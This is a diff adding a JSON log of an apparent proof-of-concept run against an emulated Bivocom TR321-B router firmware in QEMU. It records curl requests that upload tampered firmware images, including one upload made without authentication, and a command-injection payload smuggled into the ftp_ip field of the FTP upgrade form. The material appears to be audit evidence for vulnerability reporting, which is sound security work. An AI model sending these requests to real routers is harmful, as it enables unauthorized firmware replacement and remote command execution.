@@ -1,0 +1,115 @@
+{
+  "firmware": "Bivocom TR321-B Bivocom321-B1-21.1.0.22.img",
+  "start": "2026-12-29T07:18:22+08:00",
+  "qemu": "qemu-system-mipsel -name B06-15-poc -no-user-config -M malta -cpu 24Kf -accel tcg -m 384 -kernel /home/tangzhizhuo/datasets/kernels/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/lab-initrd.cpio.gz -append 'console=ttyS0,115200 rdinit=/lab/start rootfstype=ramfs panic=0 loglevel=7' -display none -monitor none -serial file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/emulation_evidence/poc_fullsystem/final/console_ttyS0.log -serial file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/emulation_evidence/poc_fullsystem/final/transcript_ttyS1.log -no-reboot -nic user,model=pcnet,restrict=on,net=192.168.1.0/24,host=192.168.1.2,hostfwd=tcp:127.0.0.1:35903-192.168.1.1:80",
+  "host_port": 35903,
+  "guest": "http://192.168.1.1 (hostfwd 127.0.0.1:35903)",
+  "lab_changes": [
+    "sbin/mtd -> poc/lab/mtd_shim.sh (vendor binary at /lab/mtd.real, sha256 aed391de6470a2257cacc2d3f9dfbff251bc56c78150b0d0be3e93d7e4cc3c44)",
+    "etc/shadow admin hash -> lab value (vendor value is an unknown MD5-crypt hash)",
+    "/lab scripts, test images, mii.ko/pcnet32.ko"
+  ],
+  "images_sha256": {
+    "vendor": "0643b5c0829a9bcb0385f93c0be0cb2974ed9e47433516384fa410391dddcd06",
+    "tampered": "e29988cba351ed6a5560fb50c0d34ebc206c019b4be88fcea73ec0f714cb005b",
+    "truncated": "37846ea7b98e7db16d9ce68f0d76f3b9dd4d5120a49934651adbae229303d0af",
+    "renamed": "55b30f0079b256bc2694298dbf96cf435994ee0afa4e1932e1715a8902b1a65a"
+  },
+  "admin_hash_in_ram_disk": "$1$lbsltB06$7WtwbZyHOAbPqf20lAVHI1",
+  "http": [
+    {
+      "step": "00_unauth_get",
+      "time": "2026-12-29T07:18:54+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 http://127.0.0.1:35903/cgi-bin/luci/admin/administrate/router_upgrade",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 2236
+    },
+    {
+      "step": "00_unauth_upload",
+      "time": "2026-12-29T07:19:24+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -F image=@/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/poc_img/tampered.img http://127.0.0.1:35903/cgi-bin/luci/admin/administrate/router_upgrade",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 100 Continue",
+      "bytes": 185
+    },
+    {
+      "step": "01_login",
+      "time": "2026-12-29T07:19:24+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -c /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt --data-urlencode username=admin --data-urlencode password=LabPass1 http://127.0.0.1:35903/cgi-bin/luci",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 10386
+    },
+    {
+      "step": "03_upgrade_page",
+      "time": "2026-12-29T07:19:25+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 2564
+    },
+    {
+      "step": "04_upload_renamed_control",
+      "time": "2026-12-29T07:19:28+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -F image=@/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/poc_img/renamed.img 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 100 Continue",
+      "bytes": 2755
+    },
+    {
+      "step": "05_upload_tampered",
+      "time": "2026-12-29T07:19:30+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -F image=@/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/poc_img/tampered.img 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 100 Continue",
+      "bytes": 2087
+    },
+    {
+      "step": "06_upload_truncated",
+      "time": "2026-12-29T07:19:31+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -F image=@/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/poc_img/truncated.img 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 100 Continue",
+      "bytes": 2090
+    },
+    {
+      "step": "07_ftp_inject",
+      "time": "2026-12-29T07:19:32+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt --data-urlencode save_config=2 --data-urlencode ftp_flash=2 --data-urlencode 'ftp_ip=127.0.0.1; id > /tmp/pwned; grep -E '\"'\"'^(Name|PPid|Uid|Gid):'\"'\"' /proc/$$/status >> /tmp/pwned; #' --data-urlencode ftp_port=21 --data-urlencode ftp_path=/x.img --data-urlencode ftp_username=a --data-urlencode ftp_password=b 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 2059
+    },
+    {
+      "step": "08_reupload_tampered",
+      "time": "2026-12-29T07:19:35+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 90 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -F image=@/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/poc_img/tampered.img 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 100 Continue",
+      "bytes": 2087
+    },
+    {
+      "step": "09_step2_flash",
+      "time": "2026-12-29T07:19:44+08:00",
+      "cmd": "curl -q --noproxy '*' -sS --http1.1 -i --max-time 60 -b /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Bivocom/TR321__B06-15/_work/emu/cookies.txt -d step=2 -d keep=1 'http://127.0.0.1:35903/cgi-bin/luci/;stok=<token>/admin/administrate/router_upgrade'",
+      "curl_exit": 0,
+      "status": "HTTP/1.1 200 OK",
+      "bytes": 1867
+    }
+  ],
+  "qemu_pid": 1818158,
+  "net_ready": {
+    "after_s": 28.51,
+    "result": "@@NET_READY"
+  },
+  "luci_login": "ok (session cookie sysauth + URL token)",
+  "inject_wait": "@@PWNED_CONTENT_END",
+  "tampered_img_md5": "9f1db829f6ae2095722651e5c9fc5c69",
+  "tampered_img_size": 9961408,
+  "after_shim": "qemu exited",
+  "end": "2026-12-29T07:20:24+08:00",
+  "qemu_exit": 0,
+  "elapsed_s": 122.02,
+  "stop_reason": "@@MTD_SHIM vendor mtd"
+}
